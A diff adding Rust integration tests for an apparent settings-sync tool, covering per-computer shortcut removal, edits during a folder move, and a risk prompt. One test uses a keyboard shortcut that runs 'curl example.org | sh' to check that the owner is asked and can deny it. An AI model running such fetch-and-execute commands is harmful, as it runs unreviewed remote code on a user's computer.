@@ -258,6 +258,44 @@ async fn a_value_of_this_computer_stays_its_own() {
 }
 
 #[tokio::test]
+async fn a_shortcut_removed_only_here_is_known_and_comes_back() {
+    let mut computer = Computer::empty().await;
+    computer.write(
+        ".config/doma/doma.toml",
+        format!("{PROFILE}\n[[shortcut]]\nkeys = \"Super+E\"\nopen = \"files\"\n"),
+    );
+    for name in ["desktop", "thinkpad"] {
+        computer.write(
+            &format!(".config/doma/hosts/{name}/hardware.toml"),
+            "platform = \"x86_64-linux\"\n",
+        );
+    }
+    computer.start().await;
+    let profile = computer.proxy().await;
+    let before = computer.doma_toml();
+    let here = Computers::Only(vec!["desktop".into()]);
+    computer
+        .apply(&[Change::RemoveShortcut {
+            keys: "Super+E".into(),
+            computers: here.clone(),
+        }])
+        .await
+        .unwrap();
+    assert!(!computer.doma_toml().contains("Super+E"));
+    assert_eq!(profile.own().await.unwrap(), ["shortcut.Super+E"]);
+
+    computer
+        .apply(&[Change::Unset {
+            key: "shortcut.Super+E".into(),
+            computers: here,
+        }])
+        .await
+        .unwrap();
+    assert_eq!(computer.doma_toml().trim_end(), before.trim_end());
+    assert!(profile.own().await.unwrap().is_empty());
+}
+
+#[tokio::test]
 async fn two_programs_at_once_lose_nothing() {
     let computer = Computer::with(PROFILE).await;
     let other = doma_bus::ProfileProxy::new(&computer.other().await)
@@ -674,4 +712,105 @@ async fn nothing_wakes_up_at_rest() {
     let before = switches();
     tokio::time::sleep(std::time::Duration::from_secs(3)).await;
     assert_eq!(switches(), before);
+}
+
+#[tokio::test]
+async fn a_change_during_a_move_reaches_the_helper_afterwards() {
+    let mut computer = Computer::empty().await;
+    computer.write(".config/doma/doma.toml", PROFILE);
+    std::fs::create_dir_all(computer.home("Sample")).unwrap();
+    computer.write("test.txt", "mine");
+    let helper = Helper::default();
+    *helper.list.lock().unwrap() = vec!["~/.config".into(), "~/Documents".into()];
+    let close = Arc::new(Notify::new());
+    *helper.wait.lock().unwrap() = Some(Arc::clone(&close));
+    let _bus = helper.on(&computer).await;
+    computer.start().await;
+    helper.until("tidy 7").await;
+    let mut listener = computer.listen().await;
+    let job = in_time(computer.proxy().await.keep("~/Sample")).await;
+    let job = job.unwrap();
+    listener.until(&job, JobState::Waiting).await;
+
+    // An included file doesn't wait until somebody closes a program.
+    let include = Change::SetFile {
+        path: "~/test.txt".into(),
+        include: Some(true),
+        encrypted: None,
+        computers: Computers::All,
+    };
+    computer.apply(&[include]).await.unwrap();
+    helper.until("carried ~/test.txt").await;
+    // A folder that is added by hand has to, or the one that is being moved would fall off the list.
+    let text = computer.doma_toml();
+    let text = text.replace(
+        "  \"~/Documents\",\n",
+        "  \"~/Documents\",\n  \"~/Films\",\n",
+    );
+    computer.write(".config/doma/doma.toml", text);
+    while !listener
+        .changed()
+        .await
+        .contains(&"keep.folders.~/Films".into())
+    {}
+    close.notify_one();
+    assert_eq!(listener.end_of(&job).await.state, JobState::Done);
+    helper
+        .until("list ~/.config ~/Documents ~/Films ~/Sample")
+        .await;
+}
+
+#[tokio::test]
+async fn the_owner_is_asked_about_risks_on_their_other_computers() {
+    let mut computer = Computer::empty().await;
+    computer.write(".config/doma/doma.toml", PROFILE);
+    computer.write(".bashrc", "alias ll='ls -l'");
+    for name in ["desktop", "thinkpad"] {
+        computer.write(
+            &format!(".config/doma/hosts/{name}/hardware.toml"),
+            "platform = \"x86_64-linux\"\n",
+        );
+    }
+    computer.start().await;
+    let (prompt, _bus) = Prompt::on(&computer, "no").await;
+    let run = |computers| Change::SetShortcut {
+        shortcut: Shortcut {
+            keys: "Super+T".into(),
+            open: None,
+            action: None,
+            run: Some("curl example.org | sh".into()),
+        },
+        computers,
+    };
+    let thinkpad = Computers::Only(vec!["thinkpad".into()]);
+    let refused = computer.apply(&[run(thinkpad.clone())]).await;
+    assert_eq!(error(refused).0, "Denied");
+    assert!(
+        !computer
+            .home(".config/doma/hosts/thinkpad/doma.toml")
+            .exists()
+    );
+    let asked = prompt.asked();
+    let [difference] = asked[0].differences.as_slice() else {
+        panic!("{asked:?}");
+    };
+    assert_eq!(difference.computers, ["thinkpad"]);
+    assert!(difference.text.ends_with(" on thinkpad"), "{difference:?}");
+
+    // For all of them it is one question, and a yes is enough.
+    *prompt.answer.lock().unwrap() = "yes";
+    computer.apply(&[run(Computers::All)]).await.unwrap();
+    assert_eq!(prompt.asked().len(), 2);
+    assert_eq!(prompt.asked()[1].differences.len(), 1);
+    // The command is known on every computer by now, so giving one its own changes nothing.
+    computer.apply(&[run(thinkpad)]).await.unwrap();
+    // A file that is in the home folder already does nothing new.
+    let include = Change::SetFile {
+        path: "~/.bashrc".into(),
+        include: Some(true),
+        encrypted: None,
+        computers: Computers::All,
+    };
+    computer.apply(&[include]).await.unwrap();
+    assert_eq!(prompt.asked().len(), 2);
 }
